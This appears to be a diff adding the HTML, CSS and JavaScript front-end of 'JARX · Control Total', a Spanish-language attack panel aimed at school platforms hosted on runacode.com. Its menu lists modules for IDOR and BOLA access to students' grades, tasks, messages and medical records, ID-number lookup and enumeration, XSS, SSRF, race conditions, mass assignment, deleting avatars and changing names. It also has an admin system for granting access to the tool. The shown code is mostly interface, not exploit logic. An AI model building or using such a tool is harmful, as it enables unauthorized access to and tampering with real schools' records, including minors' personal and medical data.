@@ -1,0 +1,1003 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#000">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<title>JARX · Control Total</title>
+<link rel="icon" type="image/png" href="/jarx.png">
+<style>
+:root{--bg:#000;--glass:rgba(24,24,28,.62);--glass2:rgba(255,255,255,.045);--sep:rgba(255,255,255,.09);
+--sep2:rgba(255,255,255,.18);--text:#f5f5f7;--muted:#98989f;--muted2:#636369;
+--blue:#0a84ff;--green:#30d158;--amber:#ff9f0a;--red:#ff453a;--teal:#64d2ff;--purple:#bf5af2;
+--bs:rgba(10,132,255,.14);--gs:rgba(48,209,88,.14);--as:rgba(255,159,10,.14);--rs:rgba(255,69,58,.14);
+--r:18px;--rs2:12px;--font:-apple-system,BlinkMacSystemFont,"SF Pro Display","Segoe UI",sans-serif;
+--mono:"SF Mono",ui-monospace,Menlo,Consolas,monospace;--e:cubic-bezier(.22,1,.36,1)}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;height:100%}
+body{background:var(--bg);color:var(--text);font-family:var(--font);font-size:15px;line-height:1.5;
+ display:flex;flex-direction:column;overflow:hidden;-webkit-font-smoothing:antialiased;letter-spacing:-.01em}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:0;
+ background:radial-gradient(900px 520px at 12% -10%,rgba(10,132,255,.09),transparent 70%),
+ radial-gradient(700px 480px at 92% 105%,rgba(94,92,230,.08),transparent 70%)}
+body.neon-red{--blue:#ff5e6c;--green:#ff7a85;--teal:#ff8a95;--amber:#ff6b78;--bs:rgba(255,94,108,.14);
+ --gs:rgba(255,122,133,.14);--as:rgba(255,107,120,.14)}
+body.neon-red::before{background:radial-gradient(900px 520px at 12% -10%,rgba(255,69,88,.12),transparent 70%),
+ radial-gradient(700px 480px at 92% 105%,rgba(255,94,108,.09),transparent 70%)}
+::selection{background:var(--bs)}
+header{display:flex;align-items:center;gap:10px;padding:0 16px;min-height:56px;flex-shrink:0;z-index:30;
+ background:rgba(10,10,12,.72);backdrop-filter:blur(30px) saturate(190%);border-bottom:.5px solid var(--sep)}
+header img{height:28px;max-width:60px;border-radius:6px;flex-shrink:0}
+.title{font-weight:650;font-size:16px;white-space:nowrap}
+.title small{color:var(--muted);font-weight:400;font-size:11.5px;margin-left:7px}
+.spacer{flex:1}
+.pill,.btn-top{display:inline-flex;align-items:center;gap:7px;padding:6px 11px;border-radius:999px;
+ font-size:11.5px;font-weight:600;background:var(--glass2);border:.5px solid var(--sep);color:var(--muted);white-space:nowrap}
+.btn-top{border-radius:9px;font-family:inherit;cursor:pointer;transition:all .2s var(--e)}
+.btn-top:hover{color:var(--text);background:rgba(255,255,255,.1)}
+.btn-top:disabled{opacity:.35;cursor:default}
+.dot{width:7px;height:7px;border-radius:50%;background:var(--red)}
+.pill.on{color:var(--green);background:var(--gs);border-color:rgba(48,209,88,.25)}
+.pill.on .dot{background:var(--green);box-shadow:0 0 10px var(--green)}
+.pill.admin{color:var(--amber);background:var(--as);border-color:rgba(255,159,10,.3)}
+.pill.admin .dot{background:var(--amber);box-shadow:0 0 10px var(--amber)}
+.pill.target{font-family:var(--mono);font-size:10px;color:var(--teal)}
+main{flex:1;display:grid;grid-template-columns:236px minmax(0,1fr);min-height:0;position:relative;z-index:1}
+nav{background:rgba(12,12,14,.6);backdrop-filter:blur(28px);border-right:.5px solid var(--sep);
+ padding:10px 9px 28px;overflow-y:auto;scrollbar-width:none}
+nav::-webkit-scrollbar{display:none}
+nav .g{padding:15px 11px 5px;color:var(--muted2);font-size:10px;font-weight:700;letter-spacing:1px;text-transform:uppercase}
+nav button{display:flex;align-items:center;gap:10px;width:100%;text-align:left;background:none;border:none;
+ color:var(--text);padding:9px 11px;margin:1px 0;border-radius:10px;font-family:inherit;font-size:13px;
+ cursor:pointer;transition:all .2s var(--e)}
+nav button:hover{background:rgba(255,255,255,.055)}
+nav button.sel{background:var(--bs);color:var(--blue);font-weight:600}
+nav button .ico{width:22px;height:20px;display:flex;align-items:center;justify-content:center;font-size:10px;
+ font-weight:700;font-family:var(--mono);color:var(--muted);border:.5px solid var(--sep);border-radius:6px;flex-shrink:0}
+nav button.sel .ico{color:var(--blue);border-color:rgba(10,132,255,.35)}
+nav button.locked{opacity:.28;pointer-events:none}
+nav button.lock-admin{color:var(--red);background:var(--rs);opacity:.75}
+.admin-only{display:none}
+section.panel{overflow-y:auto;padding:24px 26px 36px;min-height:0;animation:up .35s var(--e) both}
+@keyframes up{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+@keyframes spin{to{transform:rotate(360deg)}}
+@keyframes shine{0%{background-position:-200% 0}100%{background-position:200% 0}}
+@keyframes floatGlow{0%,100%{opacity:.45}50%{opacity:1}}
+.sheen{position:relative;overflow:hidden}
+.sheen::before{content:"";position:absolute;inset:0;pointer-events:none;
+ background:linear-gradient(110deg,transparent 30%,rgba(255,255,255,.35) 48%,rgba(100,210,255,.22) 52%,transparent 70%);
+ background-size:220% 100%;animation:shine 4.5s linear infinite}
+#boot-splash{position:fixed;inset:0;z-index:950;display:none;align-items:center;justify-content:center;
+ background:#000;backdrop-filter:blur(20px)}
+#boot-splash.show{display:flex;animation:up .45s var(--e)}
+#boot-splash .boot-card{position:relative;overflow:hidden;text-align:center;padding:32px 40px;border-radius:20px;
+ background:rgba(24,24,28,.72);border:.5px solid rgba(10,132,255,.35);
+ box-shadow:0 1px 0 rgba(255,255,255,.08) inset,0 24px 70px rgba(0,0,0,.7)}
+#boot-splash .boot-card::before{content:"";position:absolute;inset:0;pointer-events:none;
+ background:linear-gradient(110deg,transparent 30%,rgba(255,255,255,.22) 50%,transparent 70%);
+ background-size:220% 100%;animation:shine 2s linear infinite}
+#boot-splash .boot-dot{width:44px;height:44px;margin:0 auto 16px;border-radius:50%;
+ border:2px solid rgba(10,132,255,.2);border-top-color:var(--blue);animation:spin .8s linear infinite}
+#boot-splash h2{margin:0;font-size:18px;font-weight:650;letter-spacing:-.02em}
+#boot-splash p{margin:8px 0 0;color:var(--muted);font-size:12.5px}
+.head{display:flex;align-items:center;gap:10px;margin:0 0 16px;padding-bottom:13px;border-bottom:.5px solid var(--sep)}
+.head h2{margin:0;font-size:18px;font-weight:700;letter-spacing:-.025em}
+.head .actions{margin-left:auto;display:flex;gap:6px}
+.hero,.util-hero{background:linear-gradient(135deg,rgba(10,132,255,.14),rgba(94,92,230,.06));
+ border:.5px solid rgba(10,132,255,.28);border-radius:var(--r);padding:18px 20px;margin-bottom:14px;
+ box-shadow:0 1px 0 rgba(255,255,255,.06) inset,0 14px 40px rgba(0,0,0,.35)}
+.hero h3,.util-hero h3{margin:0 0 5px;font-size:17px;font-weight:700}
+.hero p,.util-hero p{margin:0 0 12px;color:var(--muted);font-size:12.5px}
+.card{background:rgba(24,24,28,.62);border:.5px solid var(--sep2);border-radius:var(--rs2);
+ padding:14px 16px;margin-top:10px;box-shadow:0 1px 0 rgba(255,255,255,.05) inset}
+.card h3{margin:0 0 4px;font-size:14px;font-weight:650;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.card p{margin:0 0 10px;color:var(--muted);font-size:12px}
+.group{background:var(--glass);border:.5px solid var(--sep2);border-radius:var(--rs2);overflow:hidden;margin-top:10px}
+.row-cell{display:flex;align-items:center;gap:11px;padding:11px 14px;border-bottom:.5px solid var(--sep);font-size:13.5px}
+.row-cell:last-child{border-bottom:none}
+.cell-ico{width:28px;height:28px;border-radius:7px;display:flex;align-items:center;justify-content:center;
+ background:var(--glass2);border:.5px solid var(--sep);font-size:10px;font-weight:700;font-family:var(--mono);color:var(--muted);flex-shrink:0}
+.cell-body{flex:1;min-width:0}
+.cell-title{font-weight:550}
+.cell-sub{display:block;color:var(--muted2);font-size:10.5px;margin-top:1px}
+.tag{font-size:10px;font-weight:700;padding:2px 8px;border-radius:999px;flex-shrink:0}
+.tag.ok{background:var(--gs);color:var(--green)}.tag.warn{background:var(--as);color:var(--amber)}
+.tag.bad{background:var(--rs);color:var(--red)}.tag.info{background:var(--bs);color:var(--blue)}
+.admin-banner{display:flex;align-items:center;gap:10px;padding:9px 13px;margin-bottom:12px;border-radius:10px;
+ background:var(--as);border:.5px solid rgba(255,159,10,.32);color:var(--amber);font-size:10.5px;font-weight:700;letter-spacing:.8px;text-transform:uppercase}
+.admin-banner .ab-line{flex:1;height:1px;background:linear-gradient(90deg,rgba(255,159,10,.4),transparent)}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:7px;background:var(--blue);color:#fff;
+ border:none;padding:11px 16px;min-height:42px;border-radius:10px;font-family:inherit;font-size:13.5px;
+ font-weight:600;cursor:pointer;transition:all .22s var(--e);box-shadow:0 4px 16px rgba(10,132,255,.22);white-space:nowrap}
+.btn:hover:not(:disabled){filter:brightness(1.12);transform:translateY(-1px)}
+.btn:active:not(:disabled){transform:scale(.97)}
+.btn:disabled{opacity:.42;cursor:default}
+.btn.green{background:var(--green);color:#03150a}
+.btn.red{background:var(--red);color:#fff}
+.btn.amber{background:var(--amber);color:#1b1100}
+.btn.ghost{background:var(--glass2);color:var(--text);border:.5px solid var(--sep2);box-shadow:none}
+.btn.sm{min-height:36px;padding:8px 12px;font-size:12px}
+.btn-row{display:flex;flex-wrap:wrap;gap:8px;margin-top:11px}
+.btn-row>.btn{flex:1 1 0;min-width:0;margin-top:0}
+label{display:block;color:var(--muted);font-size:12px;font-weight:600;margin:14px 0 6px}
+label:first-of-type{margin-top:0}
+.hint{color:var(--muted2);font-size:11.5px;margin-top:5px;line-height:1.5}
+.hint code{color:var(--teal);background:rgba(100,210,255,.08);padding:1px 5px;border-radius:4px;font-family:var(--mono);font-size:10.5px}
+input,textarea,select{width:100%;background:var(--glass2);border:.5px solid var(--sep2);color:var(--text);
+ padding:11px 13px;font-family:inherit;font-size:14px;border-radius:10px;outline:none;transition:all .2s var(--e)}
+input:focus,textarea:focus,select:focus{border-color:rgba(10,132,255,.8);box-shadow:0 0 0 3px rgba(10,132,255,.16)}
+textarea{resize:vertical;min-height:74px;font-family:var(--mono);font-size:12px}
+select{appearance:none;background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='8'%3E%3Cpath fill='%2398989f' d='M1 1l5 5 5-5'/%3E%3C/svg%3E");
+ background-repeat:no-repeat;background-position:right 14px center;padding-right:32px;cursor:pointer}
+.row{display:flex;gap:10px}.row>*{flex:1 1 0;min-width:0}
+.check{display:flex;align-items:center;gap:10px;font-size:13px;margin-top:11px;cursor:pointer}
+.check input{width:auto;accent-color:var(--blue)}
+.checklist{display:flex;flex-direction:column;gap:7px;margin-top:11px}
+.checklist label{display:flex;align-items:center;gap:12px;margin:0;padding:11px 14px;background:var(--glass);
+ border:.5px solid var(--sep2);border-radius:10px;cursor:pointer;user-select:none}
+.checklist input[type=checkbox]{position:absolute;opacity:0;width:0;height:0}
+.switch{width:45px;height:27px;border-radius:99px;background:#39393d;position:relative;flex-shrink:0;transition:background .28s var(--e)}
+.switch::after{content:"";position:absolute;top:2px;left:2px;width:23px;height:23px;border-radius:50%;background:#fff;
+ box-shadow:0 2px 6px rgba(0,0,0,.35);transition:transform .28s var(--e)}
+.checklist input:checked+.switch{background:var(--green)}
+.checklist input:checked+.switch::after{transform:translateX(18px)}
+.checklist input.danger-sw:checked+.switch{background:var(--red)}
+.cl-name{flex:1;font-size:13px}
+.loading{display:none;align-items:center;justify-content:center;gap:9px;padding:9px 13px;margin-top:11px;
+ border-radius:10px;background:var(--glass2);border:.5px solid var(--sep);color:var(--muted);font-size:12px}
+.loading.show{display:flex}
+.spinner{width:15px;height:15px;border-radius:50%;border:2px solid rgba(255,255,255,.14);border-top-color:var(--blue);animation:spin .75s linear infinite}
+.result{margin-top:12px;padding:14px;background:#040406;border:.5px solid var(--sep);border-radius:11px;
+ font-family:var(--mono);font-size:12px;line-height:1.65;white-space:pre-wrap;word-break:break-word;
+ max-height:440px;overflow:auto;display:none}
+.result.show{display:block}
+.sheet-mask{position:fixed;inset:0;background:rgba(0,0,0,.82);backdrop-filter:blur(20px);
+ z-index:500;display:none;align-items:center;justify-content:center;padding:16px}
+.sheet-mask.show{display:flex}
+.sheet{width:100%;max-width:430px;background:var(--glass);backdrop-filter:blur(28px) saturate(190%);
+ border:.5px solid var(--sep2);border-radius:22px;padding:26px 22px;max-height:92vh;overflow-y:auto;
+ box-shadow:0 32px 90px rgba(0,0,0,.8);animation:up .35s var(--e)}
+#profile-mask,#panel-setup-mask{z-index:700;background:#000}
+#profile-mask .sheet,#panel-setup-mask .sheet{background:#000;box-shadow:none}
+.grabber{width:36px;height:5px;border-radius:99px;background:var(--sep2);margin:0 auto 16px}
+.sheet h1{margin:0 0 6px;font-size:20px;font-weight:700;text-align:center;letter-spacing:-.03em}
+.sheet .sub{color:var(--muted);font-size:12.5px;text-align:center;margin:0 0 18px}
+#toast-wrap{position:fixed;top:70px;right:16px;z-index:900;display:flex;flex-direction:column;gap:7px;pointer-events:none}
+.toast{background:rgba(28,28,32,.9);backdrop-filter:blur(20px);border:.5px solid var(--sep2);border-radius:13px;
+ padding:11px 15px;font-size:12.5px;box-shadow:0 12px 36px rgba(0,0,0,.6);opacity:0;transform:translateY(-6px);
+ transition:all .28s var(--e);max-width:340px}
+.toast.show{opacity:1;transform:none}
+.toast.ok{color:var(--green)}.toast.err{color:var(--red)}.toast.info{color:var(--blue)}
+#mobile-bar{display:none;align-items:center;gap:2px;padding:6px 6px calc(6px+env(safe-area-inset-bottom,0px));
+ background:rgba(10,10,12,.84);backdrop-filter:blur(28px);border-top:.5px solid var(--sep2);z-index:30}
+#mobile-bar button{flex:1;display:flex;flex-direction:column;align-items:center;gap:3px;background:none;border:none;
+ color:var(--muted);font-family:inherit;font-size:10px;font-weight:600;padding:5px 2px;border-radius:9px}
+#mobile-bar button.sel{color:var(--blue);background:var(--bs)}
+#mobile-bar button span.g{font-size:14px;font-family:var(--mono)}
+#mobile-drawer{display:none;position:fixed;inset:0;z-index:450;background:rgba(0,0,0,.72);backdrop-filter:blur(18px)}
+#mobile-drawer.show{display:block}
+#mobile-drawer .sheet{position:absolute;left:0;right:0;bottom:0;max-width:none;max-height:78vh;border-radius:22px 22px 0 0;margin:0}
+#mobile-drawer button{display:flex;align-items:center;gap:10px;width:100%;text-align:left;background:var(--glass2);
+ border:.5px solid var(--sep);color:var(--text);padding:10px 12px;margin:4px 0;border-radius:10px;font-family:inherit;font-size:13px}
+#mobile-drawer button.sel{color:var(--blue);background:var(--bs)}
+#mobile-drawer .g{padding:12px 6px 4px;font-size:10px;font-weight:700;color:var(--muted2);text-transform:uppercase}
+.pf-card{position:relative;background:#000000;color:#111;border:2px solid #7b2ff7;border-radius:8px;
+ box-shadow:0 1px 0 #22c55e inset,-3px 0 0 #0a84ff,3px 0 0 #30d158,0 24px 70px rgba(123,47,247,.22);
+ overflow:hidden;animation:up .4s var(--e) both}
+.pf-banner{position:relative;overflow:hidden;display:flex;align-items:center;gap:10px;
+ padding:10px 16px;background:linear-gradient(90deg,#0a0a0f,#131322);color:#f5f5f7;
+ border-bottom:1px solid rgba(123,47,247,.45);font-size:12px;font-weight:800;
+ letter-spacing:2.5px;font-family:var(--mono)}
+.pf-banner::before{content:"";position:absolute;inset:0;pointer-events:none;
+ background:linear-gradient(110deg,transparent 30%,rgba(10,132,255,.35) 47%,rgba(48,209,88,.28) 53%,transparent 70%);
+ background-size:220% 100%;animation:shine 3.5s linear infinite}
+.pf-banner .pf-bline{flex:1;height:1px;background:linear-gradient(90deg,rgba(123,47,247,.8),transparent)}
+.pf-body{position:relative;display:flex;align-items:flex-start;gap:22px;padding:20px}
+.pf-card::after{content:"JARX";position:absolute;right:14px;bottom:8px;font-family:var(--mono);
+ font-size:13px;font-weight:900;letter-spacing:3px;color:rgba(123,47,247,.55);pointer-events:none;
+ animation:floatGlow 3s ease-in-out infinite}
+.pf-avatar{animation:floatGlow 4s ease-in-out infinite}
+.pf-left{width:190px;flex-shrink:0;text-align:center}
+.pf-avatar{width:170px;height:170px;border-radius:50%;overflow:hidden;margin:0 auto 12px;
+ background:linear-gradient(180deg,#cdeeff 0%,#cdeeff 55%,#a8d84a 55%,#a8d84a 72%,#6f9b00 72%,#6f9b00 100%)}
+.pf-avatar img{width:100%;height:100%;object-fit:cover}
+.pf-name{font-size:17px;font-weight:400;line-height:1.35;color:#ffffff;text-transform:none}
+.pf-id{margin-top:6px;font-size:17px;font-weight:600;color:#ffffff}
+.pf-right{flex:1;min-width:0;display:flex;flex-direction:column;gap:4px;padding-top:8px}
+.pf-line{font-size:16px;font-weight:400;color:#ffffff;word-break:break-word;line-height:1.4}
+@media(max-width:1100px){.pill.target{display:none}}
+@media(max-width:760px){
+ header{padding:0 10px;min-height:50px;gap:6px}.title small{display:none}.title{font-size:15px}
+ header img{height:22px;max-width:44px}.btn-top{padding:6px 8px;font-size:11px}
+ main{display:flex;flex-direction:column}nav{display:none}
+ section.panel{flex:1;padding:16px 14px 24px;width:100%}
+ #mobile-bar{display:flex;overflow-x:auto;scrollbar-width:none}
+ #mobile-bar::-webkit-scrollbar{display:none}
+ .row{flex-direction:column;gap:0}.btn{width:100%}.btn-row>.btn{width:auto;flex:1 1 130px}
+ input,textarea,select{font-size:16px;padding:10px 11px}
+ .card,.hero,.util-hero{padding:14px}.card h3,.hero h3{font-size:14px}
+ .head h2{font-size:16px}label{font-size:11.5px;margin:10px 0 5px}
+ .pf-card{flex-direction:column;align-items:center;gap:14px}.pf-left{width:100%}.pf-avatar{width:140px;height:140px}
+ .pf-line{font-size:12px}#toast-wrap{top:58px;right:10px;left:10px}.toast{max-width:none}
+}
+</style>
+</head>
+<body>
+<header>
+  <img src="/jarx.png" alt="JARX">
+  <div class="title">JARX <small>Control Total</small></div>
+  <span class="pill target" id="target-pill"></span>
+  <div class="spacer"></div>
+  <button class="btn-top" id="btn-neon">NEON</button>
+  <button class="btn-top" id="btn-lang">ES/EN</button>
+  <div class="pill" id="status-pill"><span class="dot"></span><span id="st-txt">Sin sesión</span></div>
+  <button class="btn-top" id="btn-logout" disabled>Salir</button>
+</header>
+<div id="toast-wrap"></div>
+
+<div id="boot-splash"><div class="boot-card">
+  <div class="boot-dot"></div>
+  <h2>preparando tu herramienta :)</h2>
+  <p>JARX · Control Total</p>
+</div></div>
+
+<div class="sheet-mask" id="login-mask">
+  <div class="sheet" id="login-box">
+    <div class="grabber"></div>
+    <h1 data-es="Bienvenido" data-en="Welcome">Bienvenido</h1>
+    <p class="sub" data-es="Acceso restringido. Usa tu cuenta o credenciales de administrador."
+       data-en="Restricted access. Use your account or admin credentials.">Acceso restringido. Usa tu cuenta o credenciales de administrador.</p>
+    <label for="lg-user">Usuario / Cédula</label><input type="text" id="lg-user" autocomplete="username">
+    <label for="lg-pass">Contraseña</label><input type="password" id="lg-pass" autocomplete="current-password">
+    <button class="btn" id="lg-btn" style="width:100%">Entrar</button>
+    <button class="btn ghost sm" id="lg-diag-btn" style="width:100%;margin-top:8px">Comprobar conexión</button>
+    <div id="login-msg" style="color:var(--red);font-size:12px;text-align:center;margin-top:10px"></div>
+    <div id="login-diag" class="result show" style="margin-top:10px;display:none"></div>
+  </div>
+</div>
+
+<div class="sheet-mask" id="denied-mask">
+  <div class="sheet">
+    <div class="grabber"></div>
+    <h1 style="color:var(--red)">No tienes acceso lo sentimos</h1>
+    <p class="sub">Tu cuenta aún no tiene acceso. Completa el formulario y el administrador lo revisará en su panel.</p>
+    <button class="btn amber" id="denied-ask" style="width:100%">Solicitar acceso</button>
+    <div id="req-form" style="display:none;margin-top:16px;padding-top:16px;border-top:.5px solid var(--sep)">
+      <label>Usuario / Cédula</label><input type="text" id="rq-user">
+      <label>Nombre</label><input type="text" id="rq-nombre">
+      <label>Apellido</label><input type="text" id="rq-apellido">
+      <label>Grado</label><input type="text" id="rq-grado">
+      <button class="btn" id="rq-send" style="width:100%">Enviar solicitud</button>
+      <div id="req-msg" class="hint" style="text-align:center"></div>
+    </div>
+  </div>
+</div>
+
+<div class="sheet-mask" id="panel-setup-mask">
+  <div class="sheet">
+    <div class="grabber"></div>
+    <h1>inserta la url de el runachay de tu Unidad Educativa!</h1>
+    <p class="sub">Solo <code>https://xxxxxxxx.runacode.com</code>. O ingresa tu cédula: se consulta <code>https://runachay.runacode.com/public/</code> y te lleva a tu UE.</p>
+    <label>Modo</label><select id="ps-mode"><option value="url">URL de la UE</option><option value="cedula">Cédula</option></select>
+    <div id="ps-url-box"><label>URL</label><input type="text" id="ps-url" placeholder="https://nuevoshorizontes.runacode.com"></div>
+    <div id="ps-ced-box" style="display:none"><label>Cédula</label><input type="text" id="ps-ced" placeholder="10 dígitos"></div>
+    <label class="check"><input type="checkbox" id="ps-remember" checked> Recordarme</label>
+    <button class="btn" id="ps-go" style="width:100%">CONTINUAR</button>
+    <div id="ps-msg" class="hint" style="text-align:center"></div>
+    <button class="btn ghost sm" id="ps-skip" style="width:100%">Usar destino actual</button>
+  </div>
+</div>
+
+<div class="sheet-mask" id="prompt-mask">
+  <div class="sheet">
+    <div class="grabber"></div>
+    <h2 id="prompt-title">El proceso pide un dato</h2>
+    <p class="why hint" id="prompt-why"></p>
+    <div id="prompt-exact" class="result show" style="display:block"></div>
+    <label id="prompt-label">Valor</label><input type="text" id="prompt-input">
+    <div class="btn-row"><button class="btn" id="prompt-send">Enviar</button><button class="btn red" id="prompt-kill">Detener</button></div>
+  </div>
+</div>
+
+<div class="sheet-mask" id="profile-mask">
+  <div class="sheet" style="max-width:620px">
+    <div class="grabber"></div>
+    <div id="profile-content"></div>
+    <button class="btn ghost" id="profile-close" style="width:100%">Cerrar</button>
+  </div>
+</div>
+
+<div class="sheet-mask" id="confirm-mask">
+  <div class="sheet" style="max-width:420px">
+    <div class="grabber"></div>
+    <h1>¿Estás seguro de subir el rango?</h1>
+    <p class="sub" id="confirm-sub"></p>
+    <div class="btn-row"><button class="btn green" id="confirm-yes">SÍ, CONFIRMAR</button><button class="btn ghost" id="confirm-no">Cancelar</button></div>
+  </div>
+</div>
+
+<main>
+<nav id="nav">
+  <div class="g">Empezar</div>
+  <button data-mod="home" class="sel"><span class="ico">01</span><span>Inicio</span></button>
+  <button data-mod="status" class="locked"><span class="ico">02</span><span>Mi sesión</span></button>
+  <button data-mod="students" class="locked"><span class="ico">03</span><span>Mis estudiantes</span></button>
+  <button data-mod="target_session" class="locked"><span class="ico">TS</span><span>Sesión objetivo</span></button>
+  <div class="g">Acciones</div>
+  <button data-mod="idor" class="locked"><span class="ico">04</span><span>Ver usuario</span></button>
+  <button data-mod="mobile" class="locked"><span class="ico">05</span><span>Token móvil</span></button>
+  <button data-mod="upload" class="locked"><span class="ico">06</span><span>Subir avatar</span></button>
+  <button data-mod="oracle" class="locked"><span class="ico">07</span><span>Oráculo cédula</span></button>
+  <div class="g">Herramientas</div>
+  <button data-mod="bulk" class="locked" data-min="ranger"><span class="ico">08</span><span>Enumerar</span></button>
+  <button data-mod="mobile_bola" class="locked"><span class="ico">09</span><span>Comparar estudiantes</span></button>
+  <button data-mod="comms" class="locked"><span class="ico">10</span><span>Bandeja</span></button>
+  <button data-mod="dece" class="locked"><span class="ico">11</span><span>DECE</span></button>
+  <button data-mod="dece_dir" class="locked"><span class="ico">12</span><span>Directorio</span></button>
+  <button data-mod="xss" class="locked"><span class="ico">13</span><span>Texto reflejado</span></button>
+  <button data-mod="route_xss" class="locked"><span class="ico">14</span><span>Inyección de ruta</span></button>
+  <button data-mod="debug" class="locked"><span class="ico">15</span><span>Errores servidor</span></button>
+  <button data-mod="headers" class="locked"><span class="ico">16</span><span>Cabeceras</span></button>
+  <button data-mod="fingerprint" class="locked"><span class="ico">17</span><span>Fingerprint</span></button>
+  <button data-mod="fp_special" class="locked" data-min="admin"><span class="ico">S1</span><span>Fingerprint Special</span></button>
+  <button data-mod="borrar" class="locked" data-min="coadmin"><span class="ico">18</span><span>Borrar avatares</span></button>
+  <button data-mod="name" class="locked"><span class="ico">19</span><span>Cambiar nombres</span></button>
+  <button data-mod="cambiadatos" class="locked"><span class="ico">20</span><span>Formulario datos</span></button>
+  <button data-mod="voting" class="locked"><span class="ico">21</span><span>Votación</span></button>
+  <button data-mod="whoops" class="locked"><span class="ico">22</span><span>Error móvil</span></button>
+  <button data-mod="raid" class="locked"><span class="ico">23</span><span>Cadenas</span></button>
+  <button data-mod="web" class="locked"><span class="ico">24</span><span>Petición libre</span></button>
+  <div class="g">Vulns nuevas</div>
+  <button data-mod="mass_assign" class="locked"><span class="ico">25</span><span>Mass assignment</span></button>
+  <button data-mod="ssrf" class="locked" data-min="admin"><span class="ico">26</span><span>SSRF</span></button>
+  <button data-mod="cors" class="locked"><span class="ico">27</span><span>CORS</span></button>
+  <button data-mod="redirect" class="locked"><span class="ico">28</span><span>Open redirect</span></button>
+  <button data-mod="racer" class="locked" data-min="admin"><span class="ico">29</span><span>Race condition</span></button>
+  <button data-mod="anon_cedula" class="locked"><span class="ico">N1</span><span>Lookup anónimo</span></button>
+  <button data-mod="msg_detail" class="locked"><span class="ico">N2</span><span>Leer mensaje BOLA</span></button>
+  <button data-mod="tasks_bola" class="locked"><span class="ico">N3</span><span>Tareas BOLA</span></button>
+  <button data-mod="grades_bola" class="locked"><span class="ico">N4</span><span>Notas BOLA</span></button>
+  <button data-mod="medical" class="locked"><span class="ico">N5</span><span>Ficha médica</span></button>
+  <button data-mod="teacher_sup" class="locked"><span class="ico">N6</span><span>Supervisión docente</span></button>
+  <div class="g">Almacén</div>
+  <button data-mod="ue_students" class="locked"><span class="ico">EU</span><span>Estudiantes por UE</span></button>
+  <button data-mod="users" class="locked" data-min="coadmin"><span class="ico">US</span><span>Users (perfiles)</span></button>
+  <div class="g admin-only">Administrador</div>
+  <button data-mod="admin_requests" class="admin-only locked"><span class="ico">A1</span><span>Solicitudes</span></button>
+  <button data-mod="admin_allowed" class="admin-only locked"><span class="ico">A2</span><span>Permitidos</span></button>
+  <button data-mod="admin_admitted" class="admin-only locked"><span class="ico">U5</span><span>Usuarios admitidos</span></button>
+  <button data-mod="admin_roles" class="admin-only locked"><span class="ico">U4</span><span>Roles de acceso</span></button>
+  <button data-mod="admin_ues" class="admin-only locked"><span class="ico">U1</span><span>UE registradas</span></button>
+  <button data-mod="ues_scanned" class="admin-only locked"><span class="ico">U3</span><span>UE escaneadas</span></button>
+  <button data-mod="admin_users_activity" class="admin-only locked"><span class="ico">U2</span><span>Actividad</span></button>
+  <button data-mod="admin_raids" class="admin-only locked"><span class="ico">A3</span><span>Rangos / raids</span></button>
+  <button data-mod="lockdown" class="admin-only locked"><span class="ico">A4</span><span>Bloqueos</span></button>
+  <button data-mod="admin_settings" class="admin-only locked"><span class="ico">A5</span><span>Ajustes</span></button>
+  <button data-mod="admin_audit" class="admin-only locked"><span class="ico">A6</span><span>Registro</span></button>
+  <button data-mod="admin_sessions" class="admin-only locked"><span class="ico">A7</span><span>Sesiones</span></button>
+  <button data-mod="admin_killall" class="admin-only locked"><span class="ico">A8</span><span>Emergencia</span></button>
+</nav>
+<section class="panel" id="panel-left">
+  <div class="head"><h2 id="mod-title">Inicio</h2></div>
+  <div id="mod-body"></div>
+</section>
+</main>
+
+<div id="mobile-bar">
+  <button data-tab="home" class="sel"><span class="g">01</span><span>Inicio</span></button>
+  <button data-tab="idor"><span class="g">04</span><span>Usuario</span></button>
+  <button data-tab="upload"><span class="g">06</span><span>Subir</span></button>
+  <button data-tab="borrar"><span class="g">18</span><span>Borrar</span></button>
+  <button data-tab="more"><span class="g">==</span><span>Menú</span></button>
+</div>
+<div id="mobile-drawer"><div class="sheet"><div class="grabber"></div><div id="mobile-drawer-list"></div></div></div>
+
+<script>
+const T=(es,en)=>LANG()==="es"?es:en;
+function LANG(){return localStorage.getItem("jarx_lang")||"es"}
+let IS_ADMIN=false, ROLE="", LOCKED=[], SETTINGS={}, ALLOW_RAIDS=true, RAID_FLAGS={}, DENIED=false;
+let RC_USER=null, RC_PASS=null, LINKED=[], UE="", BASE="";
+const $=s=>document.querySelector(s);
+const panel=$("#mod-body"), titleEl=$("#mod-title");
+const esc=s=>String(s==null?"":s).replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]));
+const pretty=(o,n=6000)=>JSON.stringify(o,null,2).slice(0,n);
+function syncUE(){
+  UE=localStorage.getItem("jarx_ue")||"https://nuevoshorizontes.runacode.com";
+  BASE=UE.replace(/^https?:\/\//,"")+"/public";
+  const p=$("#target-pill"); if(p)p.textContent=BASE;
+}
+function ep(url){return `<div class="group" style="margin:9px 0 14px"><div class="row-cell"><span class="cell-ico">GET</span><span class="cell-body"><span class="cell-title" style="font-family:var(--mono);font-size:11px;color:var(--teal)">${esc(url)}</span></span></div></div>`}
+function field(l,i,h){return `<label>${l}</label>${i}`+(h?`<div class="hint">${h}</div>`:"")}
+function hint(t){return `<p class="hint" style="margin:0 0 14px">${t}</p>`}
+function resBox(){return `<div class="result" id="result-box"></div>`}
+function showResult(t){const r=$("#result-box");if(!r)return;r.textContent=t;r.classList.add("show")}
+function qs(raw){const o={};if(raw)raw.split("&").forEach(kv=>{const i=kv.indexOf("=");const k=i<0?kv:kv.slice(0,i);if(k)o[decodeURIComponent(k)]=decodeURIComponent(i<0?"":kv.slice(i+1))});return o}
